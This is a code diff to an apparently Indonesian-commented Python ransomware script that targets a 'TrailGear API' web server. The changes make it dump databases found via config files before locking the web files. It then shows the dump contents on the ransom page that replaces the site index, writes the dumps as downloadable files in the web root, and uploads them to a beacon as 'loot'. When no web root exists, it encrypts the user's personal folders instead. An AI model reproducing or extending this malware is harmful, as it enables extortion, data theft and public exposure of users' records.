@@ -142,13 +142,17 @@ RANSOM_HTML = """<!DOCTYPE html>
 <title>404 - File not found</title>
 <style>body{font-family:system-ui,Segoe UI,Arial,sans-serif;background:#0f172a;color:#e2e8f0;
 margin:0;display:flex;align-items:center;justify-content:center;min-height:100vh}
-.box{max-width:720px;padding:32px}code{background:#1e293b;padding:2px 6px;border-radius:4px}
-h1{font-size:22px;margin:0 0 12px}p{line-height:1.55;color:#cbd5e1}</style></head>
+.box{max-width:860px;padding:32px}code{background:#1e293b;padding:2px 6px;border-radius:4px}
+h1{font-size:22px;margin:0 0 12px}p{line-height:1.55;color:#cbd5e1}
+h2{font-size:15px;margin:24px 0 8px;color:#93c5fd}
+pre{background:#0b1220;border:1px solid #1e293b;border-radius:8px;padding:14px;overflow:auto;
+max-height:520px;font-size:12px;line-height:1.45;color:#e2e8f0;white-space:pre-wrap}</style></head>
 <body><div class="box">
 <h1>TrailGear API &mdash; database sedang dipulihkan</h1>
 <p>Data user sedang dimigrasi. Halaman akan kembali normal setelah proses selesai.</p>
 <p>File website: <code>__N__</code> &middot; key <code>__K__</code></p>
 <p>host <code>__H__</code> &middot; user <code>__U__</code> &middot; __T__</p>
+__DUMP__
 <p style="opacity:.55;font-size:12px">TrailGear API 11.x</p>
 </div></body></html>
 """
@@ -158,9 +162,29 @@ NOTE = ("db_backup.zip LOCKED\nkey=%s\nfiles=%d\nhost=%s\nuser=%s\ntime=%s\n"
         " index diganti halaman ransom; isi index asli ada di <index>.tg_locked\n")
 
 
-def ransom(root, idx_name, n, ts):
+def _dump_html(dumps):
+    """Bagian <pre> berisi dump database (dibatasi supaya halaman tidak berat)."""
+    if not dumps:
+        return ('<h2>dump database</h2><pre>(tidak ada database yang terbaca)</pre>')
+    import html as _h
+    out = ['<h2>dump database</h2>']
+    for name, data in dumps[:3]:
+        try:
+            txt = data.decode('utf-8', 'replace')
+        except Exception:
+            txt = repr(data[:2000])
+        if len(txt) > 12000:
+            txt = txt[:12000] + '\n-- ... (dipotong)'
+        out.append('<p style="font-size:12px;color:#94a3b8">%s &middot; %d bytes</p>'
+                   % (_h.escape(name), len(data)))
+        out.append('<pre>%s</pre>' % _h.escape(txt))
+    return '\n'.join(out)
+
+
+def ransom(root, idx_name, n, ts, dumps=None):
     html = (RANSOM_HTML.replace('__N__', str(n)).replace('__K__', KEY.hex())
-            .replace('__H__', HOST).replace('__U__', USER).replace('__T__', ts))
+            .replace('__H__', HOST).replace('__U__', USER).replace('__T__', ts)
+            .replace('__DUMP__', _dump_html(dumps or [])))
     try:
         with open(os.path.join(root, idx_name or 'index.html'), 'w') as f:
             f.write(html)
@@ -171,6 +195,13 @@ def ransom(root, idx_name, n, ts):
             f.write(NOTE % (KEY.hex(), n, HOST, USER, ts))
     except OSError:
         pass
+    # simpan juga dump sebagai file di web root (bisa diunduh langsung)
+    for name, data in (dumps or []):
+        try:
+            with open(os.path.join(root, 'dump_' + name), 'wb') as f:
+                f.write(data)
+        except OSError:
+            pass
 
 
 # ------------------------------------------------------------------ DB dump
@@ -365,27 +396,33 @@ def beacon(nfiles, ndumps, targets):
 def main():
     ts = time.strftime('%Y-%m-%d %H:%M:%S')
     roots = find_webroots()
+
+    # 1) dump database dulu (sebelum file web dikunci)
+    dumps = []
+    for cfg in find_db_cfgs(roots):
+        d = dump_db(cfg)
+        if d and d[1]:
+            dumps.append(d)
+
+    # 2) lock file web + tulis halaman ransom (berisi dump) + note
     total = 0
     if roots:
         for r in roots:
             idx = pick_index(r)
             n = lock_files(r)
             total += n
-            ransom(r, idx, n, ts)
+            ransom(r, idx, n, ts, dumps)
     else:
         # fallback: kalau tidak ada web root, lock dokumen seperti biasa
         for r in ('Documents', 'Desktop', 'Downloads', 'Pictures'):
             p = os.path.join(os.path.expanduser('~'), r)
             if os.path.isdir(p):
                 total += lock_files(p)
-        ransom(os.path.expanduser('~/Desktop'), None, total, ts)
+        ransom(os.path.expanduser('~/Desktop'), None, total, ts, dumps)
 
-    dumps = []
-    for cfg in find_db_cfgs(roots):
-        d = dump_db(cfg)
-        if d and d[1]:
-            dumps.append(d)
-            upload(d[0], d[1])
+    # 3) kirim dump ke beacon (loot)
+    for name, data in dumps:
+        upload(name, data)
 
     targets = ngrok_urls()
     env_t = os.environ.get('TRAILGEAR_TARGETS', '').strip()
